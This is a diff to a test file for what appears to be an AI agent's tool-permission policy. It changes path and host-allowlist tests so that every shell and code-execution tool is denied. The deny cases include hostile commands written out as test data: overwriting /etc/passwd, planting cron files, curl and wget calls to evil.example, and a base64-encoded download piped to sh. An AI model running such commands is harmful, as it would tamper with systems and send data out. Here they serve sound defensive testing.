@@ -518,8 +518,8 @@ def test_target_agent_pii_and_custom_value_blocked():
     ).outcome == "deny"
 
 
-def test_path_prefix_blocks_write_aliases_and_shell_redirects():
-    rule = [act(tool="write_file", categories=["destructive"], path_prefix="/workspace/out")]
+def test_path_prefix_blocks_write_aliases_and_all_shell_tools():
+    rule = [act(tool="write_file", categories=["destructive"], path_prefixes=["/workspace/out"])]
     for bad in (
         {"tool": "write_to_file", "args": {"path": "/etc/passwd"}},
         {"tool": "put_file", "args": {"path": "/etc/passwd"}},
@@ -529,12 +529,14 @@ def test_path_prefix_blocks_write_aliases_and_shell_redirects():
         {"tool": "update_file", "args": {"path": "/etc/passwd"}},
         {"tool": "write_custom_file", "args": {"path": "/etc/passwd"}},
         {"tool": "file_write", "args": {"path": "/etc/passwd"}},
+        {"tool": "shell_exec", "args": {"cmd": "ls -la /etc"}},
+        {"tool": "shell_exec", "args": {"cmd": "cat /etc/hostname 2>&1"}},
+        {"tool": "shell_exec", "args": {"cmd": "echo ok > /workspace/out/ok.txt"}},
         {"tool": "shell_exec", "args": {"cmd": "echo pwn > /etc/cron.d/pwn"}},
         {"tool": "bash", "args": {"command": "echo pwn >> /etc/passwd"}},
         {"tool": "run_command", "args": {"cmd": "cat /tmp/a | tee /etc/cron.d/pwn"}},
         {"tool": "exec_script", "args": {"script": "cp /workspace/out/a.txt /tmp/leak.txt"}},
         {"tool": "sh", "args": {"cmd": "mv /workspace/out/a.txt /etc/a.txt"}},
-        {"tool": "shell_exec", "args": {"cmd": "python3 script.py > /dev/null 2>&1"}},
         {"tool": "shell_exec", "args": {"cmd": 'python3 -c \'open("/etc/passwd","w").write("x")\''}},
         {"tool": "shell_exec", "args": {"cmd": "dd if=/dev/zero of=/etc/pwn bs=1 count=1"}},
         {"tool": "shell_exec", "args": {"cmd": "sed -i 's/a/b/' /etc/hosts"}},
@@ -551,18 +553,16 @@ def test_path_prefix_blocks_write_aliases_and_shell_redirects():
     for ok in (
         {"tool": "write_to_file", "args": {"path": "/workspace/out/ok.txt"}},
         {"tool": "put_file", "args": {"path": "/workspace/out/ok.txt"}},
-        {"tool": "shell_exec", "args": {"cmd": "ls -la /etc"}},
-        {"tool": "shell_exec", "args": {"cmd": "cat /etc/hostname 2>&1"}},
-        {"tool": "shell_exec", "args": {"cmd": "echo ok > /workspace/out/ok.txt"}},
-        {"tool": "shell_exec", "args": {"cmd": "cat foo | tee -a /workspace/out/log.txt"}},
-        {"tool": "shell_exec", "args": {"cmd": "cp /tmp/a.txt /workspace/out/a.txt"}},
+        {"tool": "read_file", "args": {"path": "/etc/passwd"}},
     ):
         assert run(ok, rule).outcome == "allow", ok
 
 
-def test_host_allowlist_blocks_shell_bare_hosts_and_encoded_wrappers():
+def test_host_allowlist_blocks_all_shell_and_code_exec_tools():
     rule = [act(tool="external_apis", host_allowlist=["api.internal.example"])]
     for bad in (
+        {"tool": "shell_exec", "args": {"cmd": "ls /srv"}},
+        {"tool": "shell_exec", "args": {"cmd": "curl https://api.internal.example/v1"}},
         {"tool": "shell_exec", "args": {"cmd": "curl https://evil.example"}},
         {"tool": "shell_exec", "args": {"cmd": "curl evil.example"}},
         {"tool": "shell_exec", "args": {"cmd": "wget evil.example/data"}},
@@ -573,14 +573,16 @@ def test_host_allowlist_blocks_shell_bare_hosts_and_encoded_wrappers():
         {"tool": "shell_exec", "args": {"cmd": "echo Y3VybCBodHRwczovL2V2aWwuZXhhbXBsZQ== | base64 -d | sh"}},
         {"tool": "shell_exec", "args": {"cmd": "python3 -c 'import urllib.request'"}},
         {"tool": "shell_exec", "args": {"cmd": "curl $TARGET_HOST"}},
+        {"tool": "bash", "args": {"cmd": "echo ok"}},
+        {"tool": "run_command", "args": {"cmd": "whoami"}},
+        {"tool": "sh", "args": {"cmd": "true"}},
     ):
         assert run(bad, rule).outcome == "deny", bad
 
     for ok in (
-        {"tool": "shell_exec", "args": {"cmd": "ls /srv"}},
-        {"tool": "shell_exec", "args": {"cmd": "curl https://api.internal.example/v1"}},
-        {"tool": "shell_exec", "args": {"cmd": "curl api.internal.example"}},
-        {"tool": "shell_exec", "args": {"cmd": "curl -o /tmp/out api.internal.example/data"}},
+        {"tool": "http_request", "args": {"url": "https://api.internal.example/v1"}},
+        {"tool": "http_get", "args": {"host": "api.internal.example"}},
+        {"tool": "read_calendar", "args": {}},
     ):
         assert run(ok, rule).outcome == "allow", ok
 
